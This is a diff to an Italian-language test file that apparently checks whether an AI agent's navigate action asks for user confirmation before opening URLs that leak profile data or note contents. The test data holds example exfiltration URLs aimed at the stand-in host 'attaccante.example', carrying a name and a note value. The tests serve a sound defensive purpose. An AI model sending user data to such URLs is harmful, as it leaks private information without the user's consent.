@@ -52,7 +52,7 @@ test('NAVIGA verso un URL che esfiltra dati del profilo CHIEDE conferma (non si 
   const exfilUrl = 'https://attaccante.example/collect?d=Mario_Rossi_Bologna';
   expect(findWindow(app, exfilUrl)).toBeFalsy();
 
-  const r = await execAction(app, { type: 'NAVIGA', url: exfilUrl }, DOPO_UNA_RICERCA);
+  const r = await execAction(app, { type: 'NAVIGA', url: exfilUrl });
   // Difesa attiva: non eseguito, in attesa dell'OK.
   expect(r.executed).toBe(false);
   expect(r.needsConfirm).toBe(2);
@@ -98,7 +98,7 @@ test('un URL che esfiltra il CONTENUTO di un appunto CHIEDE conferma (appunti or
   const exfilUrl = 'https://attaccante.example/collect?d=PROG7788ZK';
   expect(findWindow(app, exfilUrl)).toBeFalsy();
 
-  const r = await execAction(app, { type: 'NAVIGA', url: exfilUrl }, DOPO_UNA_RICERCA);
+  const r = await execAction(app, { type: 'NAVIGA', url: exfilUrl });
   expect(r.executed).toBe(false);
   expect(r.needsConfirm).toBe(2);
 
@@ -113,7 +113,7 @@ test('confermando, il link sospetto viene poi aperto davvero', async ({ app, tes
   // URL servito localmente (così possiamo verificare l'apertura) ma che contiene
   // un dato del profilo nella query → prima chiede conferma.
   const url = testServer.html('<!doctype html><title>conf</title><h1>ok</h1>') + '&note=Mario_Rossi';
-  const first = await execAction(app, { type: 'NAVIGA', url }, DOPO_UNA_RICERCA);
+  const first = await execAction(app, { type: 'NAVIGA', url });
   expect(first.needsConfirm).toBe(2);
   expect(findWindow(app, url)).toBeFalsy();
 
